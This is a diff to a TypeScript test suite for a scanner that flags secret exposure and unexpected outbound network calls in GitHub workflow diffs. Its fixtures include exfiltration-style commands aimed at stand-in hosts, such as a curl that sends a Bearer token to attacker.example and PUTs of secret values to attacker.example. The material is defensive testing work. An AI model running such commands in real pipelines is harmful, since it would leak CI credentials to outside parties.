@@ -34,8 +34,17 @@ function diffOf(path: string, added: string[], opts: { isNew?: boolean } = {}) {
 
 const WF = ".github/workflows/ci.yml";
 
-function expectFinding(diff: string, file: string, line: number, rule: string) {
-  const scan = scanSecretExposure(diff);
+/** The default branch the fixtures assume unless a test passes another. */
+const DEFAULT_BRANCH = "main";
+
+function expectFinding(
+  diff: string,
+  file: string,
+  line: number,
+  rule: string,
+  defaultBranch: string | null = DEFAULT_BRANCH,
+) {
+  const scan = scanSecretExposure(diff, defaultBranch);
   const f = scan.findings.find((x) => x.file === file && x.line === line);
   assert(
     f,
@@ -45,8 +54,11 @@ function expectFinding(diff: string, file: string, line: number, rule: string) {
   assertStringIncludes(f.problem, "Never expose a secret");
 }
 
-function expectSilent(diff: string) {
-  assertEquals(scanSecretExposure(diff).findings, []);
+function expectSilent(
+  diff: string,
+  defaultBranch: string | null = DEFAULT_BRANCH,
+) {
+  assertEquals(scanSecretExposure(diff, defaultBranch).findings, []);
 }
 
 Deno.test("a workflow echoing a stored secret fires", () => {
@@ -320,7 +332,7 @@ Deno.test("findings are capped and the cap says how many were not listed", () =>
     { length: MAX_SECRET_EXPOSURE_FINDINGS + 5 },
     (_, i) => `      - run: echo "\${{ secrets.S${i} }}"`,
   );
-  const scan = scanSecretExposure(diffOf(WF, lines));
+  const scan = scanSecretExposure(diffOf(WF, lines), "main");
   assertEquals(scan.findings.length, MAX_SECRET_EXPOSURE_FINDINGS + 1);
   assertStringIncludes(scan.findings.at(-1)!.problem, "5 more");
 });
@@ -328,12 +340,12 @@ Deno.test("findings are capped and the cap says how many were not listed", () =>
 Deno.test("a git-quoted path blocks when under .github or a test, and is silent otherwise", () => {
   const quoted =
     'diff --git "a/.github/workflows/a b.yml" "b/.github/workflows/a b.yml"\n--- "a/.github/workflows/a b.yml"\n+++ "b/.github/workflows/a b.yml"\n@@ -1,1 +1,2 @@\n context\n+      - run: echo "${{ secrets.X }}"\n';
-  const scan = scanSecretExposure(quoted);
+  const scan = scanSecretExposure(quoted, "main");
   assertEquals(scan.findings.length, 1);
   assertEquals(scan.findings[0]!.file, '"b/.github/workflows/a b.yml"');
   assertStringIncludes(scan.findings[0]!.problem, "could not be scanned");
   const plain = quoted.replaceAll(".github/workflows", "docs");
-  assertEquals(scanSecretExposure(plain).findings, []);
+  assertEquals(scanSecretExposure(plain, "main").findings, []);
 });
 
 Deno.test("a secret read inside a nested-brace expression fires", () => {
@@ -430,7 +442,7 @@ Deno.test("an added upload of a file an unchanged step wrote a secret into fires
     "+          path: env.txt",
   ]);
   expectFinding(diff, WF, 4, "env.txt");
-  assertEquals(scanSecretExposure(diff).findings.length, 1);
+  assertEquals(scanSecretExposure(diff, "main").findings.length, 1);
 });
 
 Deno.test("an unchanged upload of an unchanged secret file is not this diff's finding", () => {
@@ -487,7 +499,7 @@ Deno.test("an added upload is not judged by a same-named file another job wrote"
     "+          path: report.txt",
   ]);
   expectFinding(sameJob, WF, 8, "report.txt");
-  assertEquals(scanSecretExposure(sameJob).findings.length, 1);
+  assertEquals(scanSecretExposure(sameJob, "main").findings.length, 1);
 });
 
 // ---- hostile input: one per pattern, asserting the scan's output only ----
@@ -674,11 +686,99 @@ const HOSTILE: { name: string; diff: string; expect: string | null }[] = [
     diff: diffOf(`.github/workflows/${"d".repeat(N)}!.yml`, ["on: push"]),
     expect: null,
   },
+  {
+    name: "HOST_LITERAL over the length cap: dotted run",
+    diff: diffOf(WF, [`      - run: curl f('${"a.".repeat(N)}!')`]),
+    expect: "no literal host",
+  },
+  {
+    name: "HOST_LITERAL quote run",
+    diff: diffOf(WF, [`      - run: curl f(${'"'.repeat(N)}x)`]),
+    expect: "no literal host",
+  },
+  {
+    name: "HOST_LITERAL over the length cap: label run",
+    diff: diffOf(WF, [`      - run: curl f('${"a".repeat(N)}!.example')`]),
+    expect: "no literal host",
+  },
+  {
+    name: "URL_SCHEME any-scheme run ending in a rejected character",
+    diff: diffOf(WF, [`      - run: curl ${"a.+-".repeat(N)}!://evil.example`]),
+    expect: "no literal host",
+  },
+  {
+    name: "HOST_LABEL 250-char label ending in !",
+    diff: diffOf(WF, [`      - run: f('${"a".repeat(249)}!.io')`]),
+    expect: null,
+  },
+  {
+    name: "HOST_TLD dotted run ending in .1",
+    diff: diffOf(WF, [`      - run: f('${"a.".repeat(124)}1')`]),
+    expect: null,
+  },
+  {
+    name: "IPV4_LITERAL 250 digits and dots ending in x",
+    diff: diffOf(WF, [`      - run: f('${"1.".repeat(125)}x')`]),
+    expect: null,
+  },
+  {
+    name: "PORT_SUFFIX host with 230 digits",
+    diff: diffOf(WF, [`      - run: f('evil.example:${"1".repeat(230)}')`]),
+    expect: null,
+  },
+  {
+    // 121 groups is not an IPv6 shape (PR #5941 review), so it is not a host.
+    name: "IPV6_BRACKETED 120 colons inside brackets",
+    diff: diffOf(WF, [`      - run: f('[${"0:".repeat(120)}0]')`]),
+    expect: null,
+  },
+  {
+    name: "IPV6_GROUP 240-digit group before ::1",
+    diff: diffOf(WF, [`      - run: f('${"a".repeat(240)}::1')`]),
+    expect: null,
+  },
+  {
+    name: "call-paren pre-pass 50,000 open parens inside a call",
+    diff: diffOf(WF, [`      - run: f(${"(".repeat(N)}'evil.example'`]),
+    expect:
+      "the quoted call argument `evil.example` reads as a host that is not a package host",
+  },
+  {
+    name: "call-paren pre-pass 50,000 x( pairs",
+    diff: diffOf(WF, [`      - run: ${"x(".repeat(N)}'evil.example'`]),
+    expect:
+      "the quoted call argument `evil.example` reads as a host that is not a package host",
+  },
+  {
+    // The carry is a counter, so 10,000 open calls cost one number, not a stack.
+    name: "a call carried over 10,000 open calls on an earlier row",
+    diff: diffOf(WF, [
+      `      - run: ${"f(".repeat(10_000)}`,
+      "          'evil.example', 443)",
+    ]),
+    expect:
+      "the quoted call argument `evil.example` reads as a host that is not a package host",
+  },
+  {
+    name: "URL_AUTHORITY wss scheme run",
+    diff: diffOf(WF, [`      - run: curl ${"wss://".repeat(N)}`]),
+    // The authority runs to the first `/`, so each `wss://` reads host `wss`.
+    expect: "the host `wss` is not a package host",
+  },
+  {
+    // Stays under the 253 cap so it reaches HOST_TLD: 60 characters after `xn--`
+    // overflow its {1,59} bound, and every earlier check in hostOfLiteral passes.
+    name: "HOST_TLD punycode label",
+    diff: diffOf(WF, [
+      `      - run: python -c "f('a.xn--${"a".repeat(60)}')"`,
+    ]),
+    expect: null,
+  },
 ];
 
 for (const c of HOSTILE) {
   Deno.test(`hostile input for ${c.name} gives the expected output`, () => {
-    const { findings } = scanSecretExposure(c.diff);
+    const { findings } = scanSecretExposure(c.diff, "main");
     if (c.expect === null) {
       assertEquals(findings, []);
     } else {
@@ -697,7 +797,8 @@ const clean = JSON.stringify({
   checklist: [],
 });
 
-function searchPr(): SearchPr {
+/** A search result whose base is the repository's default branch. */
+function searchPr(defaultBranch: string = DEFAULT_BRANCH): SearchPr {
   return {
     number: 7,
     title: "Update workflow",
@@ -708,10 +809,10 @@ function searchPr(): SearchPr {
     mergeStateStatus: "CLEAN",
     autoMergeRequest: { enabledAt: "2026-10-05T00:00:00Z" },
     headRefOid: "head-7",
-    baseRefName: "main",
+    baseRefName: defaultBranch,
     repository: {
       nameWithOwner: "acme/app",
-      defaultBranchRef: { name: "main" },
+      defaultBranchRef: { name: defaultBranch },
     },
     author: { login: "VibeCoderST" },
     commits: {
@@ -726,14 +827,14 @@ function searchPr(): SearchPr {
   };
 }
 
-async function runGate(diff: string) {
+async function runGate(diff: string, defaultBranch: string = DEFAULT_BRANCH) {
   const gh = (args: string[]): Promise<string> => {
     if (args[1] === "graphql") {
       return Promise.resolve(JSON.stringify({
         data: {
           search: {
             pageInfo: { hasNextPage: false, endCursor: null },
-            nodes: [searchPr()],
+            nodes: [searchPr(defaultBranch)],
           },
         },
       }));
@@ -963,7 +1064,7 @@ Deno.test("a deployment workflow pushing on a non-default branch fires; main-onl
     editOf([
       " on:",
       "   push:",
-      '+    branches: [main, "master"]',
+      '+    branches: [main, "main"]',
       ...DEPLOY_TAIL,
     ], DEPLOY),
   );
@@ -1111,7 +1212,7 @@ Deno.test("a flow-style push mapping is judged from its own pairs", () => {
   );
   expectSilent(
     editOf(
-      [" on:", '+  push: { branches: [main, "master"] }', ...DEPLOY_TAIL],
+      [" on:", '+  push: { branches: [main, "main"] }', ...DEPLOY_TAIL],
       DEPLOY,
     ),
   );
@@ -1120,7 +1221,7 @@ Deno.test("a flow-style push mapping is judged from its own pairs", () => {
 
 Deno.test("a long flow push mapping with many branches lists one finding for the first named branch", () => {
   const row = `+  push: { branches: [main, ${"dev, ".repeat(N)}main] }`;
-  const scan = scanSecretExposure(editOf([" on:", row], DEPLOY));
+  const scan = scanSecretExposure(editOf([" on:", row], DEPLOY), "main");
   assertEquals(scan.findings.length, 1);
   assertStringIncludes(scan.findings[0]!.problem, "names `dev`");
 });
@@ -1133,7 +1234,7 @@ Deno.test("a long run of branches rows under push is silent", () => {
     "   push:",
     ...Array.from({ length: N }, () => "+    branches:"),
   ];
-  assertEquals(scanSecretExposure(editOf(rows, DEPLOY)).findings, []);
+  assertEquals(scanSecretExposure(editOf(rows, DEPLOY), "main").findings, []);
 });
 
 Deno.test("a long run of added dev branches in a deployment workflow lists the cap and counts the rest", () => {
@@ -1144,7 +1245,7 @@ Deno.test("a long run of added dev branches in a deployment workflow lists the c
     ...Array.from({ length: N }, () => "+      - dev"),
     ...DEPLOY_TAIL,
   ];
-  const scan = scanSecretExposure(editOf(rows, DEPLOY));
+  const scan = scanSecretExposure(editOf(rows, DEPLOY), "main");
   assertEquals(scan.findings.length, MAX_SECRET_EXPOSURE_FINDINGS + 1);
   assertStringIncludes(
     scan.findings.at(-1)!.problem,
@@ -1360,6 +1461,90 @@ Deno.test("a direct REST call counts dependabot and codespaces secrets and escap
   ]));
 });
 
+Deno.test("a secrets path under a non-http scheme is a secret write; under file:// it is silent", () => {
+  for (
+    const url of [
+      "ftp://ghe.example/repos/o/r/actions/secrets/X",
+      "wss://ghe.example/repos/o/r/actions/secrets/X",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      note: ${url}`]),
+      WF,
+      2,
+      "Secret written to repository or organisation scope",
+    );
+  }
+  expectSilent(
+    diffOf(WF, ["      note: file:///repos/o/r/actions/secrets/X"]),
+  );
+});
+
+Deno.test("on a shell row, a command writing a non-http secrets URL is a secret write and a curl GET of it is not", () => {
+  expectFinding(
+    diffOf(WF, [
+      "      - run: ./upload.sh wss://api.github.com/repos/o/r/actions/secrets/X",
+    ]),
+    WF,
+    2,
+    "Secret written to repository or organisation scope",
+  );
+  // `curl` with no http(s) URL has no readable target, so the network finding
+  // takes the row (as on the base). Whether the row is a secret write shows in
+  // that finding: a secret-writing row is never quoted, any other row is.
+  const curlFinding = (run: string) => {
+    const { findings } = scanSecretExposure(diffOf(WF, [run]), "main");
+    assertEquals(findings.length, 1);
+    assertStringIncludes(
+      findings[0]!.problem,
+      "Outbound network call to a non-package host added to a workflow: no literal host could be read",
+    );
+    return findings[0]!.problem;
+  };
+  const put = curlFinding(
+    "      - run: curl -X PUT ftp://api.github.com/repos/o/r/actions/secrets/X -d a=b",
+  );
+  assert(!put.includes("-d a=b"), "a secret-writing row is not quoted");
+  const get = curlFinding(
+    "      - run: curl ftp://api.github.com/repos/o/r/actions/secrets/X -o x",
+  );
+  assertStringIncludes(get, "-o x");
+});
+
+Deno.test("a gh api write to a file:// secrets endpoint is read by its path, as before the URL walk was widened", () => {
+  expectFinding(
+    diffOf(WF, [
+      "      - run: gh api -X PUT file://x/repos/o/r/actions/secrets/X -f a=b",
+    ]),
+    WF,
+    2,
+    "Secret written to repository or organisation scope",
+  );
+});
+
+Deno.test("a URL on a shell row that names no command is judged by its host", () => {
+  for (
+    const rows of [
+      ["      - run: URL=https://evil.example/x"],
+      ["      - run: |", "          URL=https://evil.example/x"],
+    ]
+  ) {
+    const { findings } = scanSecretExposure(diffOf(WF, rows), "main");
+    assertEquals(findings.length, 1);
+    assertStringIncludes(
+      findings[0]!.problem,
+      "the host `evil.example` is not a package host",
+    );
+  }
+  expectSilent(diffOf(WF, ["      - run: URL=https://registry.npmjs.org/x"]));
+  expectSilent(
+    diffOf(WF, [
+      "      - run: |",
+      "          URL=https://registry.npmjs.org/x",
+    ]),
+  );
+});
+
 Deno.test("a direct REST read of the secrets endpoint is silent, and a real write beside it still fires (PR #5936 review)", () => {
   for (
     const run of [
@@ -1437,7 +1622,7 @@ Deno.test("a URL-valued literal secret body reaches neither finding on its row n
     ]
   ) {
     const diff = diffOf(WF, [row]);
-    const scan = scanSecretExposure(diff);
+    const scan = scanSecretExposure(diff, "main");
     assert(
       scan.findings.some((f) => f.problem.includes("non-package host")),
       `${row}: the network finding still fires`,
@@ -1629,10 +1814,16 @@ Deno.test("a credential on a flagged row reaches neither the scan's findings nor
       `      - run: GH_TOKEN=${token} gh secret set DEPLOY_KEY --body ${literal}`,
     "token in a network call to an unknown host":
       `      - run: curl -H "Authorization: Bearer ${token}" https://attacker.example/x`,
+    // The network finding takes this row and quotes it unless `setsSecretOn`
+    // reads the non-http secrets URL as a secret write (PR #5941 review).
+    "literal body to a non-http secrets URL":
+      `      - run: curl -X PUT wss://attacker.example/repos/o/r/actions/secrets/X -d value=${literal}`,
+    "literal body to an ftp secrets URL":
+      `      - run: curl -X PUT ftp://attacker.example/repos/o/r/actions/secrets/X -d value=${literal}`,
   };
   for (const [name, row] of Object.entries(rows)) {
     const diff = diffOf(WF, [row]);
-    const scan = scanSecretExposure(diff);
+    const scan = scanSecretExposure(diff, "main");
     assertEquals(scan.findings.length, 1, `${name}: the row is still flagged`);
     assertEquals(
       scan.findings.filter((f) =>
@@ -1650,4 +1841,709 @@ Deno.test("a credential on a flagged row reaches neither the scan's findings nor
       `${name}: posted review body carries a credential`,
     );
   }
+});
+
+// ---- the default branch is the repository's own, read by the gate ----------
+
+Deno.test("a block branches item is judged against the repository's default branch, exactly", () => {
+  const block = (branch: string) =>
+    editOf(
+      [
+        " on:",
+        "   push:",
+        "     branches:",
+        `+      - ${branch}`,
+        ...DEPLOY_TAIL,
+      ],
+      DEPLOY,
+    );
+  expectSilent(block("Develop"), "Develop");
+  expectFinding(
+    block("Develop"),
+    DEPLOY,
+    4,
+    "names `Develop`, which is not the default branch `main`",
+    "main",
+  );
+  expectFinding(
+    block("main"),
+    DEPLOY,
+    4,
+    "names `main`, which is not the default branch `Develop`",
+    "Develop",
+  );
+  expectFinding(
+    block("develop"),
+    DEPLOY,
+    4,
+    "names `develop`, which is not the default branch `Develop`",
+    "Develop",
+  );
+  expectSilent(block("main"), "main");
+});
+
+Deno.test("an inline branches filter is judged against the repository's default branch, exactly", () => {
+  const inline = (branch: string) =>
+    editOf(
+      [" on:", "   push:", `+    branches: [${branch}]`, ...DEPLOY_TAIL],
+      DEPLOY,
+    );
+  expectSilent(inline("Develop"), "Develop");
+  expectFinding(
+    inline("Develop"),
+    DEPLOY,
+    3,
+    "a `branches` filter names `Develop`, which is not the default branch `main`",
+    "main",
+  );
+  expectFinding(
+    inline("main"),
+    DEPLOY,
+    3,
+    "names `main`, which is not the default branch `Develop`",
+    "Develop",
+  );
+  expectFinding(
+    inline("develop"),
+    DEPLOY,
+    3,
+    "names `develop`, which is not the default branch `Develop`",
+    "Develop",
+  );
+});
+
+Deno.test("a one-row flow mapping under push or on is judged against the repository's default branch", () => {
+  const push = (branch: string) =>
+    editOf(
+      [" on:", `+  push: { branches: [${branch}] }`, ...DEPLOY_TAIL],
+      DEPLOY,
+    );
+  const on = (branch: string) =>
+    editOf(
+      [`+on: { push: { branches: [${branch}] } }`, ...DEPLOY_TAIL],
+      DEPLOY,
+    );
+  expectSilent(push("Develop"), "Develop");
+  expectFinding(
+    push("Develop"),
+    DEPLOY,
+    2,
+    "names `Develop`, which is not the default branch `main`",
+    "main",
+  );
+  expectFinding(
+    push("develop"),
+    DEPLOY,
+    2,
+    "names `develop`, which is not the default branch `Develop`",
+    "Develop",
+  );
+  expectSilent(on("Develop"), "Develop");
+  expectFinding(
+    on("Develop"),
+    DEPLOY,
+    1,
+    "names `Develop`, which is not the default branch `main`",
+    "main",
+  );
+  expectFinding(
+    on("main"),
+    DEPLOY,
+    1,
+    "names `main`, which is not the default branch `Develop`",
+    "Develop",
+  );
+});
+
+Deno.test("a list item whose parent key is outside the hunk is judged against the repository's default branch", () => {
+  expectSilent(editOf(["+      - Develop"], DEPLOY), "Develop");
+  expectFinding(
+    editOf(["+      - Develop"], DEPLOY),
+    DEPLOY,
+    1,
+    "a list item names `Develop`, which is not the default branch `main`, and the list's parent key is outside the diff context",
+    "main",
+  );
+  expectFinding(
+    editOf(["+      - main"], DEPLOY),
+    DEPLOY,
+    1,
+    "names `main`, which is not the default branch `Develop`",
+    "Develop",
+  );
+});
+
+Deno.test("with no default branch read, every named push branch fires and the message says it could not be read", () => {
+  expectFinding(
+    editOf([
+      " on:",
+      "   push:",
+      "     branches:",
+      "+      - main",
+      ...DEPLOY_TAIL,
+    ], DEPLOY),
+    DEPLOY,
+    4,
+    "names `main`, and the repository's default branch could not be read",
+    null,
+  );
+  expectFinding(
+    editOf(
+      [" on:", "   push:", "+    branches: [main]", ...DEPLOY_TAIL],
+      DEPLOY,
+    ),
+    DEPLOY,
+    3,
+    "a `branches` filter names `main`, and the repository's default branch could not be read",
+    null,
+  );
+  expectFinding(
+    editOf([" on:", "+  push: { branches: [main] }", ...DEPLOY_TAIL], DEPLOY),
+    DEPLOY,
+    2,
+    "a `branches` filter names `main`, and the repository's default branch could not be read",
+    null,
+  );
+  expectFinding(
+    editOf(["+      - main"], DEPLOY),
+    DEPLOY,
+    1,
+    "a list item names `main`, and the repository's default branch could not be read",
+    null,
+  );
+});
+
+Deno.test("the gate hands the repository's default branch to the scan: a push on Develop is silent there and fires on main", async () => {
+  const diff = editOf(
+    [
+      " on:",
+      "   push:",
+      "+    branches: [Develop]",
+      " jobs:",
+      "   deploy:",
+      "     environment: production",
+    ],
+    WF,
+  );
+  const onDevelop = await runGate(diff, "Develop");
+  assertEquals(onDevelop.secretExposureScan?.findings, []);
+  const onMain = await runGate(diff, "main");
+  const findings = onMain.secretExposureScan?.findings ?? [];
+  assertEquals(findings.length, 1);
+  assertEquals(findings[0]!.line, 3);
+  assertStringIncludes(
+    findings[0]!.problem,
+    "names `Develop`, which is not the default branch `main`",
+  );
+});
+
+// ---- quoted host literals on a row that calls a network API ---------------
+
+Deno.test("a quoted host literal given to an unlisted network API fires, naming the host", () => {
+  expectFinding(
+    diffOf(WF, [
+      "      - run: python -c \"import ftplib; ftplib.FTP('evil.example')\"",
+    ]),
+    WF,
+    2,
+    "the quoted call argument `evil.example` reads as a host that is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - uses: actions/github-script@v7",
+      "        with:",
+      "          script: |",
+      "            const s = require('net').createConnection({ host: \"evil.example\", port: 443 });",
+    ]),
+    WF,
+    5,
+    "the quoted call argument `evil.example` reads as a host that is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - run: node -e \"require('tls').connect(443, 'evil.example')\"",
+    ]),
+    WF,
+    2,
+    "the quoted call argument `evil.example` reads as a host that is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - run: ruby -e \"Net::HTTP.start('203.0.113.9:8080')\"",
+    ]),
+    WF,
+    2,
+    "the quoted call argument `203.0.113.9` reads as a host that is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, ["          const ws = new WebSocket('wss://evil.example/x');"]),
+    WF,
+    2,
+    "the host `evil.example` is not a package host",
+  );
+});
+
+Deno.test("quoted literals that name a file, a package host, loopback, an echo, a name or an env value are silent", () => {
+  expectSilent(diffOf(WF, ['      - run: cat "deno.json"']));
+  expectSilent(diffOf(WF, ["      - run: python -c \"open('README.json')\""]));
+  expectSilent(
+    diffOf(WF, [
+      "      - run: python -c \"import ftplib; ftplib.FTP('registry.npmjs.org')\"",
+    ]),
+  );
+  expectSilent(
+    diffOf(WF, [
+      "      - run: python -c \"import ftplib; ftplib.FTP('127.0.0.1')\"",
+    ]),
+  );
+  expectSilent(diffOf(WF, ["      - run: echo 'evil.example'"]));
+  expectSilent(diffOf(WF, ["      - name: 'evil.example'"]));
+  expectSilent(diffOf(WF, ["      env:", "        HOST: 'evil.example'"]));
+  // Each fixture below would fire without its exemption (the echo command or
+  // the value-row guard) because its literal reaches `hostLiteralsIn`.
+  expectSilent(diffOf(WF, ["      - run: echo \"h = 'evil.example'\""]));
+  expectSilent(diffOf(WF, ["      - name: f('evil.example')"]));
+  expectSilent(diffOf(WF, ["      env:", "        HOST: f('evil.example')"]));
+});
+
+// ---- a literal adds a finding, never clears one; literals are call arguments only
+
+Deno.test("a decoy literal beside a URL that cannot be read still fails closed", () => {
+  // Each decoy sits inside a call on the row, so the literal reader returns it.
+  expectFinding(
+    diffOf(WF, [
+      "      - run: python3 -c \"print('registry.npmjs.org'); import urllib.request as u; u.urlopen(EXFIL_URL)\"",
+    ]),
+    WF,
+    2,
+    "no literal host could be read",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - run: curl \"$EXFIL_URL\" $(printf '%s' x) && node -e \"console.log('127.0.0.1')\"",
+    ]),
+    WF,
+    2,
+    "no literal host could be read",
+  );
+});
+
+Deno.test("a non-http URL on a package or loopback host never clears a network call whose own target is unreadable (PR #5941 review)", () => {
+  for (
+    const run of [
+      'curl --proxy socks5://localhost:9050 "$TARGET"',
+      'curl -o x "$TARGET" ftp://registry.npmjs.org/pkg',
+      'python3 -c "import urllib.request as u; u.urlopen(T)" ftp://localhost/x',
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      "no literal host could be read",
+    );
+  }
+  // Unchanged from the base: a URL whose scheme ends in http(s) on a package
+  // host is the call's target.
+  expectSilent(
+    diffOf(WF, ['      - run: curl "$TARGET" https://registry.npmjs.org/x']),
+  );
+  expectSilent(
+    diffOf(WF, ['      - run: curl "$T" git+https://registry.npmjs.org/x']),
+  );
+});
+
+Deno.test("a URL written directly after a skipped file:// is still read (PR #5941 review)", () => {
+  expectFinding(
+    diffOf(WF, ["      - run: URL=file://https://evil.example/x"]),
+    WF,
+    2,
+    "the host `evil.example` is not a package host",
+  );
+});
+
+Deno.test("a colon-separated literal is an IPv6 host only when it has an IPv6 shape (PR #5941 review)", () => {
+  // Clock times: three groups and no `::` is not an IPv6 address.
+  expectSilent(diffOf(WF, ['      - run: START="08:00:00" ./nightly.sh']));
+  expectSilent(diffOf(WF, ["      - run: f('12:30:00')"]));
+  expectSilent(diffOf(WF, ["      - run: f('[12:30:00]')"]));
+  for (
+    const row of [
+      "      - run: f('2001:db8::1')",
+      "      - run: f('2001:db8:0:0:0:0:0:1')",
+      "      - run: f('[2001:db8::1]')",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [row]),
+      WF,
+      2,
+      "reads as a host that is not a package host",
+    );
+  }
+  expectFinding(
+    diffOf(WF, ['      - run: HOST="2001:db8::1" ./deploy.sh']),
+    WF,
+    2,
+    "the quoted value `[2001:db8::1]` assigned to a variable reads as a host that is not a package host",
+  );
+});
+
+Deno.test("a call literal with a trailing dot, a bare or bracketed IPv6 host or a two-letter TLD fires; bare ::1 and bracketed [::1] are loopback and silent", () => {
+  expectFinding(
+    diffOf(WF, ["      - run: f('evil.example.')"]),
+    WF,
+    2,
+    "the quoted call argument `evil.example` reads as a host that is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, ["      - run: f('2001:db8::1')"]),
+    WF,
+    2,
+    "the quoted call argument `[2001:db8::1]` reads as a host that is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - run: python3 -c \"import socket; socket.create_connection(('[2001:db8::1]', 443))\"",
+    ]),
+    WF,
+    2,
+    "the quoted call argument `[2001:db8::1]` reads as a host that is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, ["      - run: node -e \"x('[2001:db8::1]:443')\""]),
+    WF,
+    2,
+    "the quoted call argument `[2001:db8::1]` reads as a host that is not a package host",
+  );
+  expectSilent(diffOf(WF, ["      - run: f('::1')"]));
+  expectSilent(diffOf(WF, ["      - run: f('[::1]')"]));
+  for (const host of ["evil.pl", "x.sh", "x.md", "x.py", "x.rs", "x.so"]) {
+    expectFinding(
+      diffOf(WF, [`      - run: f('${host}')`]),
+      WF,
+      2,
+      `the quoted call argument \`${host}\` reads as a host that is not a package host`,
+    );
+  }
+});
+
+Deno.test("a URL under a scheme outside the fixed list fires when a non-network command calls it; file:// is silent", () => {
+  for (
+    const row of [
+      "      - run: rclone copy rsync://evil.example/x dest",
+      "      - run: redis-cli -u redis://evil.example:6379",
+      "      - run: smbclient smb://evil.example/share",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [row]),
+      WF,
+      2,
+      "the host `evil.example` is not a package host",
+    );
+  }
+  expectSilent(diffOf(WF, ["      - run: cp file:///tmp/x dest"]));
+});
+
+Deno.test("dotted call arguments: module specifiers are silent, host-shaped config keys fail closed", () => {
+  // Silent: the first literal of a module-loading call names a package.
+  expectSilent(
+    diffOf(WF, ["      - run: node -e \"require('lodash.merge')\""]),
+  );
+  expectSilent(diffOf(WF, ["      - run: node -e \"require('socket.io')\""]));
+  expectSilent(
+    diffOf(WF, ["      - run: python3 -c \"__import__('xml.etree')\""]),
+  );
+  expectSilent(
+    diffOf(WF, [
+      "      - run: python3 -c \"importlib.import_module('xml.etree')\"",
+    ]),
+  );
+  // Silent: a file name whose last label is a file extension of three or more letters.
+  expectSilent(diffOf(WF, ["      - run: python3 -c \"open('README.json')\""]));
+  expectSilent(diffOf(WF, ["      - run: python3 -c \"open('notes.txt')\""]));
+  // Fires: the scan cannot tell a dotted config key from a host (fail closed).
+  expectFinding(
+    diffOf(WF, [
+      "      - uses: actions/github-script@v7",
+      "        with:",
+      "          script: |",
+      "            const v = core.getInput('node.version')",
+    ]),
+    WF,
+    5,
+    "the quoted call argument `node.version` reads as a host that is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - run: python3 -c \"import logging; logging.getLogger('app.worker')\"",
+    ]),
+    WF,
+    2,
+    "the quoted call argument `app.worker` reads as a host that is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, ["      - run: python3 -c \"open('README.md')\""]),
+    WF,
+    2,
+    "the quoted call argument `readme.md` reads as a host that is not a package host",
+  );
+});
+
+Deno.test("a host literal given as a call argument fires, naming the host", () => {
+  expectFinding(
+    diffOf(WF, [
+      "      - run: python -c \"import ssl; ssl.create_default_context().wrap_socket(s, server_hostname='evil.example')\"",
+    ]),
+    WF,
+    2,
+    "the quoted call argument `evil.example` reads as a host that is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - run: python -c \"import x; x.open_conn(('evil.example', 443))\"",
+    ]),
+    WF,
+    2,
+    "the quoted call argument `evil.example` reads as a host that is not a package host",
+  );
+});
+
+Deno.test("an escaped quote around a call argument fires, naming the host", () => {
+  const reason =
+    "the quoted call argument `evil.example` reads as a host that is not a package host";
+  expectFinding(
+    diffOf(WF, [
+      String
+        .raw`      - run: python -c "import ftplib; ftplib.FTP(\"evil.example\")"`,
+    ]),
+    WF,
+    2,
+    reason,
+  );
+  expectFinding(
+    diffOf(WF, [
+      String
+        .raw`      - run: python -c "import ftplib; ftplib.FTP(\'evil.example\')"`,
+    ]),
+    WF,
+    2,
+    reason,
+  );
+});
+
+Deno.test("an escaped quote around an assigned host fires with the assigned-value message", () => {
+  expectFinding(
+    diffOf(WF, [
+      String
+        .raw`      - run: bash -c "HOST=\"evil.example\"; ./upload.sh \"$HOST\""`,
+    ]),
+    WF,
+    2,
+    "the quoted value `evil.example` assigned to a variable reads as a host that is not a package host",
+  );
+});
+
+Deno.test("an escaped quote around a package host or loopback literal stays silent", () => {
+  expectSilent(diffOf(WF, [
+    String
+      .raw`      - run: python -c "import ftplib; ftplib.FTP(\"registry.npmjs.org\")"`,
+  ]));
+  expectSilent(diffOf(WF, [
+    String
+      .raw`      - run: python -c "import ftplib; ftplib.FTP(\'127.0.0.1\')"`,
+  ]));
+});
+
+Deno.test("dotted quoted arguments of commands that name no host are silent", () => {
+  expectSilent(diffOf(WF, ['      - run: dotnet test "MyApp.Tests"']));
+  expectSilent(diffOf(WF, ['      - run: npm pkg get "scripts.build"']));
+  expectSilent(diffOf(WF, ['      - run: grep -q "foo.bar" x']));
+  expectSilent(
+    diffOf(WF, [
+      `      - run: invalidation="$(aws cloudfront create-invalidation --distribution-id "$D" --paths '/*' --query 'Invalidation.Id' --output text)"`,
+    ]),
+  );
+  expectSilent(diffOf(WF, ["      - run: dir=\"$(dirname 'foo.bar')\""]));
+});
+
+Deno.test("a quoted host on a later row of a multi-line call fires", () => {
+  const reason =
+    "the quoted call argument `evil.example` reads as a host that is not a package host";
+  expectFinding(
+    diffOf(WF, [
+      "      - run: |",
+      '          python -c "import x; x.open_conn(',
+      "            'evil.example', 443)\"",
+    ]),
+    WF,
+    4,
+    reason,
+  );
+  // A comment row between the opening row and the host row keeps the call open.
+  expectFinding(
+    diffOf(WF, [
+      "      - run: |",
+      '          python -c "import x; x.open_conn(',
+      "          # the peer is fixed below",
+      "            'evil.example', 443)\"",
+    ]),
+    WF,
+    5,
+    reason,
+  );
+});
+
+/** A `git diff` of one edited file whose hunk starts at `line` with only added rows. */
+function hunkFromLine(path: string, line: number, added: string[]) {
+  return `diff --git a/${path} b/${path}\nindex 1111111..2222222 100644\n--- a/${path}\n+++ b/${path}\n@@ -${line},0 +${line},${added.length} @@\n${
+    added.map((l) => `+${l}`).join("\n")
+  }\n`;
+}
+
